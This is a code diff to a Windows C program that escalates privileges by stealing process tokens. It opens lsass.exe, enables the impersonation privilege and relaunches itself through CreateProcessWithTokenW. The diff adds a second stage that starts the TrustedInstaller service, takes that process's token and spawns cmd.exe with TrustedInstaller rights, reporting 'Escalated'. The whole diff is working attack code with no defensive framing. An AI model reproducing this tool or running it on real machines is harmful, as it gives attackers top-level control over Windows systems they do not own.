@@ -92,6 +92,21 @@ int main(int argc, WCHAR **argv)
 		return 1;
 	}
 
+	if (argc > 1)
+	{
+		SC_HANDLE manager = OpenSCManager(NULL, NULL, SC_MANAGER_CONNECT);
+		int e = GetLastError();
+		printf("OpenSCManager: %d\n", e);
+
+		SC_HANDLE tis = OpenServiceA(manager, "TrustedInstaller", SERVICE_ALL_ACCESS);
+		e = GetLastError();
+		printf("OpenService: %d\n", e);
+
+		StartService(tis, 0, NULL);
+		e = GetLastError();
+		printf("StartService: %d\n", e);
+	}
+
 	// Get the list of process identifiers.
 	DWORD aProcesses[1024], cbNeeded, cProcesses;
 	unsigned int i;
@@ -105,6 +120,7 @@ int main(int argc, WCHAR **argv)
 	cProcesses = cbNeeded / sizeof(DWORD);
 
 	char lsass[] = {"C:\\Windows\\System32\\lsass.exe"};
+	char ti[] = {"C:\\Windows\\servicing\\TrustedInstaller.exe"};
 	// Print the name and process identifier for each process.
 	for (i = 0; i < cProcesses; i++)
 	{
@@ -120,13 +136,16 @@ int main(int argc, WCHAR **argv)
 			ZeroMemory(exe_path, 1028);
 			GetModuleFileNameExA(hProcess, 0, exe_path, sizeof(exe_path) - 1);
 
-			if (argc < 2 && strcmp(exe_path, lsass) == 0)
+			if (argc < 2 && !strcmp(exe_path, lsass))
 			{
 				pid = aProcesses[i];
 				break;
 			}
-			else
-				MessageBox(NULL, "LOL", "LOL", NULL);
+			else if (argc >= 2 && !strcmp(exe_path, ti))
+			{
+				pid = aProcesses[i];
+				break;
+			}
 		}
 	}
 
@@ -179,28 +198,62 @@ int main(int argc, WCHAR **argv)
 		wprintf(L"Could not enable privilege SE_IMPERSONATE_NAME!\n");
 		return 1;
 	}
-	STARTUPINFO si;
-	PROCESS_INFORMATION pi;
-	ZeroMemory(&si, sizeof(STARTUPINFO));
-	ZeroMemory(&pi, sizeof(PROCESS_INFORMATION));
-	si.cb = sizeof(si);
-	BOOL ret;
 
-	HMODULE adbLib = LoadLibrary("advapi32.dll");
-	WCHAR exe[] = L"C:/Windows/System32/cmd.exe";
-	BOOL(*CreateProcessWithTokenWPtr)
-	(HANDLE, DWORD, LPCWSTR, LPWSTR, DWORD, LPVOID, LPCWSTR, LPSTARTUPINFOW, LPPROCESS_INFORMATION) = GetProcAddress(adbLib, "CreateProcessWithTokenW");
-	ret = (*CreateProcessWithTokenWPtr)(pNewToken, LOGON_NETCREDENTIALS_ONLY, exe, NULL, CREATE_NEW_CONSOLE, NULL, NULL, &si, &pi);
-	//CreateProcessWithTokenW(pNewToken, LOGON_NETCREDENTIALS_ONLY, L"C:\\Windows\\System32\\cmd.exe", NULL, CREATE_NEW_CONSOLE, NULL, NULL, &si, &pi);
-	if (!ret)
+	if (argc < 2)
 	{
-		DWORD lastError;
-		lastError = GetLastError();
-		wprintf(L"CreateProcessWithTokenW: %d\n", lastError);
-		return 1;
+		STARTUPINFO si;
+		PROCESS_INFORMATION pi;
+		ZeroMemory(&si, sizeof(STARTUPINFO));
+		ZeroMemory(&pi, sizeof(PROCESS_INFORMATION));
+		si.cb = sizeof(si);
+		BOOL ret;
+
+		HMODULE adbLib = LoadLibrary("advapi32.dll");
+		WCHAR exe[2048];
+		ZeroMemory(exe, 2048);
+		GetModuleFileNameExW(GetCurrentProcess(), 0, exe, sizeof(exe) - 1);
+		BOOL(*CreateProcessWithTokenWPtr)
+		(HANDLE, DWORD, LPCWSTR, LPWSTR, DWORD, LPVOID, LPCWSTR, LPSTARTUPINFOW, LPPROCESS_INFORMATION) = GetProcAddress(adbLib, "CreateProcessWithTokenW");
+		ret = (*CreateProcessWithTokenWPtr)(pNewToken, LOGON_NETCREDENTIALS_ONLY, exe, L"-A -B", CREATE_NEW_CONSOLE, NULL, NULL, &si, &pi);
+		//CreateProcessWithTokenW(pNewToken, LOGON_NETCREDENTIALS_ONLY, L"C:\\Windows\\System32\\cmd.exe", NULL, CREATE_NEW_CONSOLE, NULL, NULL, &si, &pi);
+		if (!ret)
+		{
+			DWORD lastError;
+			lastError = GetLastError();
+			wprintf(L"CreateProcessWithTokenW: %d\n", lastError);
+			return 1;
+		}
+		else
+		{
+			printf("Escalated");
+		}
 	}
-	else
+	else 
 	{
-		printf("Escalated");
+		STARTUPINFO si;
+		PROCESS_INFORMATION pi;
+		ZeroMemory(&si, sizeof(STARTUPINFO));
+		ZeroMemory(&pi, sizeof(PROCESS_INFORMATION));
+		si.cb = sizeof(si);
+		BOOL ret;
+
+		HMODULE adbLib = LoadLibrary("advapi32.dll");
+		WCHAR exe[] = L"C:\\windows\\system32\\cmd.exe";
+		BOOL(*CreateProcessWithTokenWPtr)
+		(HANDLE, DWORD, LPCWSTR, LPWSTR, DWORD, LPVOID, LPCWSTR, LPSTARTUPINFOW, LPPROCESS_INFORMATION) = GetProcAddress(adbLib, "CreateProcessWithTokenW");
+		ret = (*CreateProcessWithTokenWPtr)(pNewToken, LOGON_NETCREDENTIALS_ONLY, exe, L"-A -B", CREATE_NEW_CONSOLE, NULL, NULL, &si, &pi);
+		//CreateProcessWithTokenW(pNewToken, LOGON_NETCREDENTIALS_ONLY, L"C:\\Windows\\System32\\cmd.exe", NULL, CREATE_NEW_CONSOLE, NULL, NULL, &si, &pi);
+		if (!ret)
+		{
+			DWORD lastError;
+			lastError = GetLastError();
+			wprintf(L"CreateProcessWithTokenW: %d\n", lastError);
+			return 1;
+		}
+		else
+		{
+			printf("Escalated");
+		}
 	}
+	return 0;
 }
